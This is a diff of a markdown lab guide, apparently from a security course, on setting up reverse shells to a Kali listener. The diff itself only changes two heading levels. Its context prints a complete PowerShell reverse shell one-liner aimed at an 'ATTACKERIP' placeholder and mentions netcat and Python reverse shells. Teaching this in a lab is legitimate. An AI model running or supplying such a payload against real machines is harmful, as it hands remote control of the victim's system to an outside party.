@@ -60,7 +60,7 @@ Make sure you have a netcat running in another terminal listening for port 4449:
 <img width="463" height="147" alt="image" src="https://github.com/user-attachments/assets/2c921c0e-021f-447f-9b19-40ae4b903ef0" />
 
 
-### Windows PowerShell Reverse Shell
+## Windows PowerShell Reverse Shell
 We can also access our windows box using reverse shell too! With this helpful command:
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
@@ -79,7 +79,7 @@ Now run the netcat command in kali, then switch to windows and run the command a
 <img width="446" height="151" alt="image" src="https://github.com/user-attachments/assets/752c7624-d65b-4668-8fc0-4020fde5e801" />
 
 
-### Python!
+## Python!
 Login to your SEC350 rocky with your cyberlocal creds: `____.____@cyber.local@10.0.17.200`
 
 After logging in, run this command but replace XX with your kali IP and if you used a different port than **4449** then replace that as well.
